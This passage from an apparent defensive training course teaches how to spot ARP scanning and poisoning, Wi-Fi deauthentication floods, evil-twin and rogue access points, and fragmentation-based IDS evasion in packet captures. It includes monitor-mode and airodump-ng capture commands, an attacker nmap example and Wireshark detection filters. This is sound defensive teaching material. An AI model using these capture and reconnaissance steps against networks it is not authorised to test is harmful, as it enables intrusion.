+<p><img class="md-image" src="../../assets/media/ef/ef4b75c6882de70d.webp" alt="Wireshark capture showing ARP requests. Sources include ASUSTeK_c_8a:a6:a8 and PcsCompu_53:0c:ba, all to Broadcast. Requests ask 'Who has' various IPs, with responses indicating MAC addresses." width="927" height="345" loading="lazy" decoding="async" data-full="../../assets/media/ef/ef4b75c6882de70d.webp" data-caption="Wireshark capture showing ARP requests. Sources include ASUSTeK_c_8a:a6:a8 and PcsCompu_53:0c:ba, all to Broadcast. Requests ask 'Who has' various IPs, with responses indicating MAC addresses."></p>
+<p>It's possible to detect that indeed ARP requests are being propagated by a single host to all IP addresses in a sequential manner. This pattern is symptomatic of ARP scanning and is a common feature of widely-used scanners such as <code>Nmap</code>.</p>
+<p>Furthermore, we may discern that active hosts respond to these requests via their ARP replies. This could signal the successful execution of the information-gathering tactic by the attacker.</p>
+<hr>
+<h2 id="section-3-h2-3" class="anchored">Identifying Denial-of-Service</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>ARP_Poison.pcapng</code></li>
+</ul>
+<p>An attacker can exploit ARP scanning to compile a list of live hosts. Upon acquiring this list, the attacker might alter their strategy to deny service to all these machines. Essentially, they will strive to contaminate an entire subnet and manipulate as many ARP caches as possible. This strategy is also plausible for an attacker seeking to establish a man-in-the-middle position.</p>
+<p><img class="md-image" src="../../assets/media/c0/c005f2db23334b59.webp" alt="Wireshark capture showing ARP requests and replies. Source: PcsCompu_53:0c:ba, Destination: Netgear_e2:d5:c3 and Broadcast. Info includes IP addresses 192.168.10.6 to 192.168.10.10 with MAC 08:00:27:53:0c:ba, and duplicate IP detection for 192.168.10.1." width="1206" height="463" loading="lazy" decoding="async" data-full="../../assets/media/c0/c005f2db23334b59.webp" data-caption="Wireshark capture showing ARP requests and replies. Source: PcsCompu_53:0c:ba, Destination: Netgear_e2:d5:c3 and Broadcast. Info includes IP addresses 192.168.10.6 to 192.168.10.10 with MAC 08:00:27:53:0c:ba, and duplicate IP detection for 192.168.10.1."></p>
+<p>Promptly, we might note that the attacker's ARP traffic may shift its focus towards declaring new physical addresses for all live IP addresses. The intent here is to corrupt the router's ARP cache.</p>
+<p>Conversely, we may witness the duplicate allocation of <code>192.168.10.1</code> to client devices. This indicates that the attacker is attempting to corrupt the ARP cache of these victim devices with the intention of obstructing traffic in both directions.</p>
+<p><img class="md-image" src="../../assets/media/ea/eaa5d91d9d8a48e3.webp" alt="Wireshark capture showing ARP reply. Source: PcsCompu_53:0c:ba, Destination: Netgear_e2:d5:c3. Sender IP: 192.168.10.1, Target IP: 192.168.10.1. Duplicate IP detected for 192.168.10.1, also used by 2c:30:33:e2:d5:c3." width="1042" height="256" loading="lazy" decoding="async" data-full="../../assets/media/ea/eaa5d91d9d8a48e3.webp" data-caption="Wireshark capture showing ARP reply. Source: PcsCompu_53:0c:ba, Destination: Netgear_e2:d5:c3. Sender IP: 192.168.10.1, Target IP: 192.168.10.1. Duplicate IP detected for 192.168.10.1, also used by 2c:30:33:e2:d5:c3."></p>
+<h2 id="section-3-h2-4" class="anchored">Responding To ARP Attacks</h2>
+<p>Upon identifying any of these ARP-related anomalies, we might question the suitable course of action to counter these threats. Here are a couple of possibilities:</p>
+<ol>
+<li>
+<p><code>Tracing and Identification</code>: First and foremost, the attacker's machine is a physical entity located somewhere. If we manage to locate it, we could potentially halt its activities. On occasions, we might discover that the machine orchestrating the attack is itself compromised and under remote control.</p>
+</li>
+<li>
+<p><code>Containment</code>: To stymie any further exfiltration of information by the attacker, we might contemplate disconnecting or isolating the impacted area at the switch or router level. This action could effectively terminate a DoS or MITM attack at its source.</p>
+</li>
+</ol>
+<p>Link layer attacks often fly under the radar. While they may seem insignificant to identify and investigate, their detection could be pivotal in preventing the exfiltration of data from higher layers of the OSI model.</p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>802.11 Denial of Service<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>deauthandbadauth.cap</code></li>
+</ul>
+<hr>
+<p>In the domain of traffic analysis, it is invariably critical to scrutinize all aspects of link-layer protocols and communications. A prominent type of link-layer attack is the one directed at <code>802.11 (Wi-Fi)</code>. Such an attack vector is often easy for us to disregard, but given that human errors can lead to the failure of our perimeter security, it is essential that we continually audit our wireless networks.</p>
+<h2 id="section-4-h2-1" class="anchored">Capturing 802.11 Traffic</h2>
+<p>To examine our 802.11 raw traffic, we would require a <code>WIDS</code>/<code>WIPS</code> system or a wireless interface equipped with monitor mode. Similar to promiscuous mode in Wireshark, monitor mode permits us to view raw 802.11 frames and other packet types which might otherwise remain invisible.</p>
+<p>Let's assume we do possess a Wi-Fi interface capable of monitor mode. We could enumerate our wireless interfaces in Linux using the following command:</p>
+<h4>Wireless Interfaces</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwconfig
+
+wlan0     IEEE 802.11  ESSID:off/any  
+          Mode:Managed  Access Point: Not-Associated   Tx-Power=20 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><p>We have a couple of options to set our interface into monitor mode. Firstly, employing <code>airodump-ng</code>, we can use the ensuing command:</p>
+<h4>Airmon-NG</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airmon-ng start wlan0
+
+Found 2 processes that could cause trouble.
+Kill them using 'airmon-ng check kill' before putting
+the card in monitor mode, they will interfere by changing channels
+and sometimes putting the interface back in managed mode
+
+    PID Name
+    820 NetworkManager
+   1389 wpa_supplicant
+
+PHY     Interface       Driver          Chipset
+
+phy0    wlan0           rt2800usb       Ralink Technology, Corp. RT2870/RT3070
+                (mac80211 monitor mode vif enabled for [phy0]wlan0 on [phy0]wlan0mon)
+                (mac80211 station mode vif disabled for [phy0]wlan0)
+</code></pre></div><p>Secondly, using system utilities, we would need to deactivate our interface, modify its mode, and then reactivate it.</p>
+<h4>Monitor Mode</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo ifconfig wlan0 down
+sudo iwconfig wlan0 mode monitor
+sudo ifconfig wlan0 up
+</code></pre></div><p>We could verify if our interface is in <code>monitor mode</code> using the <code>iwconfig</code> utility.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwconfig
+
+wlan0mon  IEEE 802.11  Mode:Monitor  Frequency:2.457 GHz  Tx-Power=20 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><p>It's possible that our interface doesn't conform to the <code>wlan0mon</code> convention. Instead, it might bear a name such as the following.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwconfig
+
+wlan0     IEEE 802.11  Mode:Monitor  Frequency:2.457 GHz  Tx-Power=20 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><p>The crucial factor here is that the mode should be "monitor". The name of the interface isn't particularly important, and in many cases, our Linux distribution might assign it a completely different name.</p>
+<p>To commence capturing traffic from our clients and network, we can employ <code>airodump-ng</code>. We need to specify our AP's channel with <code>-c</code>, its BSSID with <code>--bssid</code>, and the output file name with <code>-w</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng -c 4 --bssid F8:14:FE:4D:E6:F1 wlan0 -w raw
+
+BSSID              PWR RXQ  Beacons    #Data, #/s  CH   MB   ENC CIPHER  AUTH ESSID
+F8:14:FE:4D:E6:F1  -23  64      115        6    0   4  130   WPA2 CCMP   PSK  HTB-Wireless
+</code></pre></div><p>We can use <code>tcpdump</code> to achieve similar outcomes, but airodump-ng proves equally effective.</p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">How Deauthentication Attacks Work</h2>
+<p>Among the more frequent attacks we might witness or detect is a deauthentication/dissociation attack. This is a commonplace link-layer precursor attack that adversaries might employ for several reasons:</p>
+<ol>
+<li>
+<p><code>To capture the WPA handshake to perform an offline dictionary attack</code></p>
+</li>
+<li>
+<p><code>To cause general denial of service conditions</code></p>
+</li>
+<li>
+<p><code>To enforce users to disconnect from our network, and potentially join their network to retrieve information</code></p>
+</li>
+</ol>
+<p>In essence, the attacker will fabricate an 802.11 deauthentication frame pretending it originates from our legitimate access point. By doing so, the attacker might manage to disconnect one of our clients from the network. Often, the client will reconnect and go through the handshake process while the attacker is sniffing.</p>
+<p><img class="md-image" src="../../assets/media/03/031e1bf586c2f36d.webp" alt="Diagram showing a terminated connection between Victim PC and HTB-Wireless. Deauthentication from Attacker PC causes a 4-Way Handshake Timeout." width="647" height="470" loading="lazy" decoding="async" data-full="../../assets/media/03/031e1bf586c2f36d.webp" data-caption="Diagram showing a terminated connection between Victim PC and HTB-Wireless. Deauthentication from Attacker PC causes a 4-Way Handshake Timeout."></p>
+<p>This attack operates by the attacker spoofing or altering the MAC of the frame's sender. The client device cannot really discern the difference without additional controls like IEEE 802.11w (Management Frame Protection). Each deauthentication request is associated with a reason code explaining why the client is being disconnected.</p>
+<p>In most scenarios, basic tools like <code>aireplay-ng</code> and <code>mdk4</code> employ reason <code>code 7</code> for deauthentication.</p>
+<h2 id="section-4-h2-3" class="anchored">Finding Deauthentication Attacks</h2>
+<p>To detect these potential attacks, we can open the related traffic capture file (<code>deauthandbadauth.cap</code>) as shown below.</p>
+<h4>Wireshark</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo wireshark deauthandbadauth.cap
+</code></pre></div><p>If we wanted to limit our view to traffic from our AP's BSSID (<code>MAC</code>), we could use the following Wireshark filter:</p>
+<ul>
+<li><code>wlan.bssid == xx:xx:xx:xx:xx:xx</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/f5/f526badbdd1e6ba5.webp" alt="Wireshark capture showing 802.11 probe responses from Unionman_4d:e6:f1 to various devices. SSID: HTB-Wireless, with sequence numbers and flags." width="1172" height="464" loading="lazy" decoding="async" data-full="../../assets/media/f5/f526badbdd1e6ba5.webp" data-caption="Wireshark capture showing 802.11 probe responses from Unionman_4d:e6:f1 to various devices. SSID: HTB-Wireless, with sequence numbers and flags."></p>
+<p>Suppose we wanted to take a look at the deauthentication frames from our BSSID or an attacker pretending to send these from our BSSID, we could use the following Wireshark filter:</p>
+<ul>
+<li><code>(wlan.bssid == xx:xx:xx:xx:xx:xx) and (wlan.fc.type == 00) and (wlan.fc.type_subtype == 12)</code></li>
+</ul>
+<p>With this filter, we specify the type of frame (<code>management</code>) with <code>00</code> and the subtype (<code>deauthentication</code>) with <code>12</code>.</p>
+<p><img class="md-image" src="../../assets/media/9a/9aba8096db6d5fd4.webp" alt="Wireshark capture showing 802.11 deauthentication frames. Source: Unionman_4d:e6:f1, Destination: d2:4e:7e:05:43:3c. Sequence numbers and flags are listed." width="1089" height="430" loading="lazy" decoding="async" data-full="../../assets/media/9a/9aba8096db6d5fd4.webp" data-caption="Wireshark capture showing 802.11 deauthentication frames. Source: Unionman_4d:e6:f1, Destination: d2:4e:7e:05:43:3c. Sequence numbers and flags are listed."></p>
+<p>We might notice right away that an excessive amount of deauthentication frames were sent to one of our client devices. This would be an immediate indicator of this attack. Additionally, if we were to open the fixed parameters under wireless management, we might notice that reason <code>code 7</code> was utilized.</p>
+<p><img class="md-image" src="../../assets/media/bc/bc4bde3e961117fc.webp" alt="Wireshark capture showing IEEE 802.11 deauthentication frame. Reason code: Class 3 frame received from nonassociated STA (0x0007)." width="1037" height="113" loading="lazy" decoding="async" data-full="../../assets/media/bc/bc4bde3e961117fc.webp" data-caption="Wireshark capture showing IEEE 802.11 deauthentication frame. Reason code: Class 3 frame received from nonassociated STA (0x0007)."></p>
+<p>As previously mentioned, if we wanted to verify this was done by an attacker, we should be able to filter even further for only deauthentication requests with reason <code>code 7</code>. As mentioned, <code>aireplay-ng</code> and <code>mdk4</code>, which are common attack tools, utilize this reason code by default. We could do with the following wireshark filter.</p>
+<ul>
+<li><code>(wlan.bssid == F8:14:FE:4D:E6:F1) and (wlan.fc.type == 00) and (wlan.fc.type_subtype == 12) and (wlan.fixed.reason_code == 7)</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/bd/bd162405bb3e8555.webp" alt="Wireshark capture showing 802.11 deauthentication frames. Source: Unionman_4d:e6:f1, Destination: d2:4e:7e:05:43:3c. Reason code: 7, with sequence numbers and flags." width="971" height="465" loading="lazy" decoding="async" data-full="../../assets/media/bd/bd162405bb3e8555.webp" data-caption="Wireshark capture showing 802.11 deauthentication frames. Source: Unionman_4d:e6:f1, Destination: d2:4e:7e:05:43:3c. Reason code: 7, with sequence numbers and flags."></p>
+<hr>
+<h2 id="section-4-h2-4" class="anchored">Revolving Reason Codes</h2>
+<p>Alternatively, a more sophisticated actor might attempt to evade this innately obvious sign by revolving reason codes. The principle to this, is that an attacker might try to evade any alarms that they could set off with a wireless intrusion detection system by changing the reason code every so often.</p>
+<p>The trick to this technique of detection is incrementing like an attacker script would. We would first start with reason code 1.</p>
+<ul>
+<li><code>(wlan.bssid == F8:14:FE:4D:E6:F1) and (wlan.fc.type == 00) and (wlan.fc.type_subtype == 12) and (wlan.fixed.reason_code == 1)</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/ad/adb3b6f61f8ead87.webp" alt="Wireshark capture showing 802.11 deauthentication frames. Source: Unionman_4d:e6:f1, Destination: d2:4e:7e:05:43:3c. Reason code: 1, with sequence numbers and flags." width="961" height="465" loading="lazy" decoding="async" data-full="../../assets/media/ad/adb3b6f61f8ead87.webp" data-caption="Wireshark capture showing 802.11 deauthentication frames. Source: Unionman_4d:e6:f1, Destination: d2:4e:7e:05:43:3c. Reason code: 1, with sequence numbers and flags."></p>
+<p>Then we would shift over to reason code 2.</p>
+<ul>
+<li><code>(wlan.bssid == F8:14:FE:4D:E6:F1) and (wlan.fc.type == 00) and (wlan.fc.type_subtype == 12) and (wlan.fixed.reason_code == 2)</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/85/85c1ee2f40629b35.webp" alt="Wireshark capture showing 802.11 deauthentication frames. Source: Unionman_4d:e6:f1, Destination: d2:4e:7e:05:43:3c. Reason code: 2, with sequence numbers and flags." width="941" height="466" loading="lazy" decoding="async" data-full="../../assets/media/85/85c1ee2f40629b35.webp" data-caption="Wireshark capture showing 802.11 deauthentication frames. Source: Unionman_4d:e6:f1, Destination: d2:4e:7e:05:43:3c. Reason code: 2, with sequence numbers and flags."></p>
+<p>We would continue this sequence.</p>
+<ul>
+<li><code>(wlan.bssid == F8:14:FE:4D:E6:F1) and (wlan.fc.type == 00) and (wlan.fc.type_subtype == 12) and (wlan.fixed.reason_code == 3)</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/a9/a998f9362931bb1c.webp" alt="Wireshark capture showing 802.11 deauthentication frames. Source: Unionman_4d:e6:f1, Destination: d2:4e:7e:05:43:3c. Reason code: 3, with sequence numbers and flags." width="988" height="464" loading="lazy" decoding="async" data-full="../../assets/media/a9/a998f9362931bb1c.webp" data-caption="Wireshark capture showing 802.11 deauthentication frames. Source: Unionman_4d:e6:f1, Destination: d2:4e:7e:05:43:3c. Reason code: 3, with sequence numbers and flags."></p>
+<p>As such, deauthentication can be a pain to deal with, but we have some compensating measures that we can implement to prevent this from occuring in the modern day and age. These are:</p>
+<ol>
+<li><code>Enable IEEE 802.11w (Management Frame Protection) if possible</code></li>
+<li><code>Utilize WPA3-SAE</code></li>
+<li><code>Modify our WIDS/WIPS detection rules</code></li>
+</ol>
+<h4>Finding Failed Authentication Attempts</h4>
+<p>Suppose an attacker was to attempt to connect to our wireless network. We might notice an excessive amount of association requests coming from one device. To filter for these we could use the following.</p>
+<ul>
+<li><code>(wlan.bssid == F8:14:FE:4D:E6:F1) and (wlan.fc.type == 00) and (wlan.fc.type_subtype == 0) or (wlan.fc.type_subtype == 1) or (wlan.fc.type_subtype == 11)</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/6e/6eae9e00f684a7d2.webp" alt="Wireshark capture showing 802.11 authentication and association response frames. Source: Unionman_4d:e6:f1, Destination: a6:8c:36:b9:f4:52. Includes sequence numbers and flags." width="977" height="467" loading="lazy" decoding="async" data-full="../../assets/media/6e/6eae9e00f684a7d2.webp" data-caption="Wireshark capture showing 802.11 authentication and association response frames. Source: Unionman_4d:e6:f1, Destination: a6:8c:36:b9:f4:52. Includes sequence numbers and flags."></p>
+<p>As such, it is important for us to be able to distinguish between legitimate 802.11 traffic and attacker traffic. Link-layer security in this perspective can mean the difference between perimiter compromise and our security.</p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Rogue Access Point &amp; Evil-Twin Attacks<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>rogueap.cap</code></li>
+</ul>
+<hr>
+<p>Addressing rogue access points and evil-twin attacks can seem like a gargantuan task due to their often elusive nature. Nevertheless, with the appropriate strategies in place, these illegitimate access points can be detected and managed effectively. In the realm of malevolent access points, rogue and evil-twin attacks invariably surface as significant concerns.</p>
+<p><img class="md-image" src="../../assets/media/d5/d5fd294db2836294.webp" alt="Diagram showing an Attacker PC connecting to HTB-Wireless (Open), which connects to a Router. HTB-Wireless (WPA2) also connects to the Router." width="588" height="354" loading="lazy" decoding="async" data-full="../../assets/media/d5/d5fd294db2836294.webp" data-caption="Diagram showing an Attacker PC connecting to HTB-Wireless (Open), which connects to a Router. HTB-Wireless (WPA2) also connects to the Router."></p>
+<p>A rogue access point primarily serves as a tool to circumvent perimeter controls in place. An adversary might install such an access point to sidestep network controls and segmentation barriers, which could, in many cases, take the form of hotspots or tethered connections. These rogue points have even been known to infiltrate air-gapped networks. Their primary function is to provide unauthorized access to restricted sections of a network. The critical point to remember here is that rogue access points are directly connected to the network.</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">Evil-Twin</h2>
+<p>An evil-twin on the other hand is spun up by an attacker for many other different purposes. The key here, is that in most cases these access points are not connected to our network. Instead, they are standalone access points, which might have a web server or something else to act as a man-in-the-middle for wireless clients.</p>
+<p><img class="md-image" src="../../assets/media/e4/e459afe9c3678e6b.webp" alt="Diagram showing an Attacker PC performing a deauthentication attack on a Victim PC connected to HTB-Wireless (Open). HTB-Wireless (WPA2) connects to a Router." width="710" height="464" loading="lazy" decoding="async" data-full="../../assets/media/e4/e459afe9c3678e6b.webp" data-caption="Diagram showing an Attacker PC performing a deauthentication attack on a Victim PC connected to HTB-Wireless (Open). HTB-Wireless (WPA2) connects to a Router."></p>
+<p>Attackers might set these up to harvest wireless or domain passwords among other pieces of information. Commonly, these attacks might also encompass a hostile portal attack.</p>
+<h2 id="section-5-h2-2" class="anchored">Airodump-ng Detection</h2>
+<p>Right away, we could utilize the ESSID filter for Airodump-ng to detect Evil-Twin style access points.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng -c 4 --essid HTB-Wireless wlan0 -w raw
+
+ CH  4 ][ Elapsed: 1 min ][ 2023-07-13 16:06    
+ BSSID              PWR RXQ  Beacons    #Data, #/s  CH   MB   ENC CIPHER  AUTH ESSID
+ F8:14:FE:4D:E6:F2   -7 100      470      155    0   4   54   OPN              HTB-Wireless
+ F8:14:FE:4D:E6:F1   -5  96      682        0    0   4  324   WPA2 CCMP   PSK  HTB-Wireless 
+</code></pre></div><p>The above example would show that in fact an attacker might have spun up an open access point that has an identical ESSID as our access point. An attacker might do this to host what is commonly referred to as a hostile portal attack. A hostile portal attack is used by attackers in order extract credentials from users among other nefarious actions.</p>
+<p>We might also want to be vigilant about deauthentication attempts, which could suggest enforcement measures from the attacker operating the evil-twin access point.</p>
+<p>To conclusively ascertain whether this is an anomaly or an Airodump-ng error, we can commence our traffic analysis efforts (<code>rogueap.cap</code>). To filter for beacon frames, we could use the following.</p>
+<ul>
+<li><code>(wlan.fc.type == 00) and (wlan.fc.type_subtype == 8)</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/b5/b59aa06af1fa3134.webp" alt="Wireshark capture showing 802.11 beacon frames. Source: Unionman_4d:e6:f1 and Unionman_4d:e6:f2, Destination: Broadcast. SSID: HTB-Wireless, with sequence numbers and flags." width="1138" height="125" loading="lazy" decoding="async" data-full="../../assets/media/b5/b59aa06af1fa3134.webp" data-caption="Wireshark capture showing 802.11 beacon frames. Source: Unionman_4d:e6:f1 and Unionman_4d:e6:f2, Destination: Broadcast. SSID: HTB-Wireless, with sequence numbers and flags."></p>
+<p>Beacon analysis is crucial in differentiating between genuine and fraudulent access points. One of the initial places to start is the <code>Robust Security Network (RSN)</code> information. This data communicates valuable information to clients about the supported ciphers, among other things.</p>
+<p>Suppose we wish to examine our legitimate access point's RSN information.</p>
+<p><img class="md-image" src="../../assets/media/4b/4b8e8a8423782be4.webp" alt="Wireshark capture showing IEEE 802.11 Wireless Management details. SSID: HTB-Wireless, supported rates, current channel: 4, country code: US. RSN Information includes cipher suites TKIP, AES, and PSK." width="731" height="425" loading="lazy" decoding="async" data-full="../../assets/media/4b/4b8e8a8423782be4.webp" data-caption="Wireshark capture showing IEEE 802.11 Wireless Management details. SSID: HTB-Wireless, supported rates, current channel: 4, country code: US. RSN Information includes cipher suites TKIP, AES, and PSK."></p>
+<p>It would indicate that WPA2 is supported with AES and TKIP with PSK as its authentication mechanism. However, when we switch to the illegitimate access point's RSN information, we may find it conspicuously missing.</p>
+<p><img class="md-image" src="../../assets/media/ec/ec18e0ed508da349.webp" alt="Wireshark capture showing IEEE 802.11 beacon frame. SSID: HTB-Wireless, supported rates, current channel: 4, and traffic indication map details." width="622" height="211" loading="lazy" decoding="async" data-full="../../assets/media/ec/ec18e0ed508da349.webp" data-caption="Wireshark capture showing IEEE 802.11 beacon frame. SSID: HTB-Wireless, supported rates, current channel: 4, and traffic indication map details."></p>
+<p>In most instances, a standard evil-twin attack will exhibit this characteristic. Nevertheless, we should always probe additional fields for discrepancies, particularly when dealing with more sophisticated evil-twin attacks. For example, an attacker might employ the same cipher that our access point uses, making the detection of this attack more challenging.</p>
+<p>Under such circumstances, we could explore other aspects of the beacon frame, such as vendor-specific information, which is likely absent from the attacker's access point.</p>
+<h2 id="section-5-h2-3" class="anchored">Finding a Fallen User</h2>
+<p>Despite comprehensive security awareness training, some users may fall prey to attacks like these. Fortunately, in the case of open network style evil-twin attacks, we can view most higher-level traffic in an unencrypted format. To filter exclusively for the evil-twin access point, we would employ the following filter.</p>
+<ul>
+<li><code>(wlan.bssid == F8:14:FE:4D:E6:F2)</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/68/682c078c1b96749b.webp" alt="Wireshark capture showing 802.11 authentication and association frames between Unionman_4d:e6:f2 and IntelCor_af:eb:91. Includes ARP probes asking 'Who has 169.254.63.254?' sent to Broadcast." width="1157" height="224" loading="lazy" decoding="async" data-full="../../assets/media/68/682c078c1b96749b.webp" data-caption="Wireshark capture showing 802.11 authentication and association frames between Unionman_4d:e6:f2 and IntelCor_af:eb:91. Includes ARP probes asking 'Who has 169.254.63.254?' sent to Broadcast."></p>
+<p>If we detect ARP requests emanating from a client device connected to the suspicious network, we would identify this as a potential compromise indicator. In such instances, we should record pertinent details about the client device to further our incident response efforts.</p>
+<ol>
+<li><code>Its MAC address</code></li>
+<li><code>Its host name</code></li>
+</ol>
+<p>Consequently, we might be able to instigate password resets and other reactive measures to prevent further infringement of our environment.</p>
+<h2 id="section-5-h2-4" class="anchored">Finding Rogue Access Points</h2>
+<p>On the other hand, detecting rogue access points can often be a simple task of checking our network device lists. In the case of hotspot-based rogue access points (such as Windows hotspots), we might scrutinize wireless networks in our immediate vicinity. If we encounter an unrecognizable wireless network with a strong signal, particularly if it lacks encryption, this could indicate that a user has established a rogue access point to navigate around our perimeter controls.</p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Fragmentation Attacks<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>nmap_frag_fw_bypass.pcapng</code></li>
+</ul>
+<hr>
+<p>When we begin to look for network anomalies, we should always consider the IP layer. Simply put, the IP layer functions in its ability to transfer packets from one hop to another. This layer uses source and destination IP addresses for inter-host communications. When we examine this traffic, we can identify the IP addresses as they exist within the IP header of the packet.</p>
+<p>However, it is essential to note that this layer has no mechanisms to identify when packets are lost, dropped, or otherwise tampered with. Instead, we need to recognize that these mishaps are handled by the transport or application layers for this data. To dissect these packets, we can explore some of their fields:</p>
+<ol>
+<li><code>Length - IP header length</code>: This field contains the overall length of the IP header.</li>
+<li><code>Total Length - IP Datagram/Packet Length</code>: This field specifies the entire length of the IP packet, including any relevant data.</li>
+<li><code>Fragment Offset</code>: In many cases when a packet is large enough to be divided, the fragmentation offset will be set to provide instructions to reassemble the packet upon delivery to the destination host.</li>
+<li><code>Source and Destination IP Addresses</code>: These fields contain the origination (source) and destination IP addresses for the two communicating hosts.</li>
+</ol>
+<p><img class="md-image" src="../../assets/media/32/32d113be55d39ef2.webp" alt="Diagram of an IPv4 header showing fields: Version, Length, Type of Service, Total Length, Identifier, Flags, Fragmented Offset, Time to Live, Protocol, Header Checksum, Source IP Address, Destination IP Address, Options and Padding." width="337" height="183" loading="lazy" decoding="async" data-full="../../assets/media/32/32d113be55d39ef2.webp" data-caption="Diagram of an IPv4 header showing fields: Version, Length, Type of Service, Total Length, Identifier, Flags, Fragmented Offset, Time to Live, Protocol, Header Checksum, Source IP Address, Destination IP Address, Options and Padding."></p>
+<h2 id="section-6-h2-1" class="anchored">Commonly Abused Fields</h2>
+<p>Innately, attackers might craft these packets to cause communication issues. Traditionally, an attacker might attempt to evade IDS controls through packet malformation or modification. As such, diving into each one of these fields and understanding how we can detect their misuse will equip us with the tools to succeed in our traffic analysis efforts.</p>
+<h2 id="section-6-h2-2" class="anchored">Abuse of Fragmentation</h2>
+<p>Fragmentation serves as a means for our legitimate hosts to communicate large data sets to one another by splitting the packets and reassembling them upon delivery. This is commonly achieved through setting a maximum transmission unit (MTU). The MTU is used as the standard to divide these large packets into equal sizes to accommodate the entire transmission. It is worth noting that the last packet will likely be smaller. This field gives instructions to the destination host on how it can reassemble these packets in logical order.</p>
+<p>Commonly, attackers might abuse this field for the following purposes:</p>
+<ol>
+<li>
+<p><code>IPS/IDS Evasion</code> - Let's say for instance that our intrusion detection controls do not reassemble fragmented packets. Well, for short, an attacker could split their nmap or other enumeration techniques to be fragmented, and as such it could bypass these controls and be reassembled at the destination.</p>
+</li>
+<li>
+<p><code>Firewall Evasion</code> - Through fragmentation, an attacker could likewise evade a firewall's controls through fragmentation. Once again, if the firewall does not reassemble these packets before delivery to the destination host, the attacker's enumeration attempt might succeed.</p>
+</li>
+<li>
+<p><code>Firewall/IPS/IDS Resource Exhaustion</code> - Suppose an attacker were to craft their attack to fragment packets to a very small MTU (10, 15, 20, and so on), the network control might not reassemble these packets due to resource constraints, and the attacker might succeed in their enumeration efforts.</p>
+</li>
+<li>
+<p><code>Denial of Service</code> - For old hosts, an attacker might utilize fragmentation to send IP packets exceeding 65535 bytes through ping or other commands. In doing so, the destination host will reassemble this malicious packet and experience countless different issues. As such, the resultant condition is successful denial-of-service from the attacker.</p>
+</li>
+</ol>
+<p>If our network mechanism were to perform correctly. It should do the following:</p>
+<ul>
+<li><code>Delayed Reassembly</code> - The IDS/IPS/Firewall should act the same as the destination host, in the sense that it waits for all fragments to arrive to reconstruct the transmission to perform packet inspection.</li>
+</ul>
+<h2 id="section-6-h2-3" class="anchored">Finding Irregularities in Fragment Offsets</h2>
+<p>In order to better understand the abovementioned mechanics, we can open the related traffic capture file in Wireshark.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">wireshark nmap_frag_fw_bypass.pcapng
+</code></pre></div><p>For starters, we might notice several ICMP requests going to one host from another, this is indicative of the starting requests from a traditional Nmap scan. This is the beginning of the host discovery process. An attacker might run a command like this.</p>
+<h4>Attacker's Enumeration</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nmap &lt;host ip&gt;
+</code></pre></div><p>In doing so, they will generate the following.</p>
+<p><img class="md-image" src="../../assets/media/cd/cdbd039b60bfb06e.webp" alt="Wireshark capture showing ICMP echo (ping) requests and replies between 192.168.10.5 and 192.168.10.1. Includes DNS queries and fragmented IP protocol entries." width="1134" height="495" loading="lazy" decoding="async" data-full="../../assets/media/cd/cdbd039b60bfb06e.webp" data-caption="Wireshark capture showing ICMP echo (ping) requests and replies between 192.168.10.5 and 192.168.10.1. Includes DNS queries and fragmented IP protocol entries."></p>
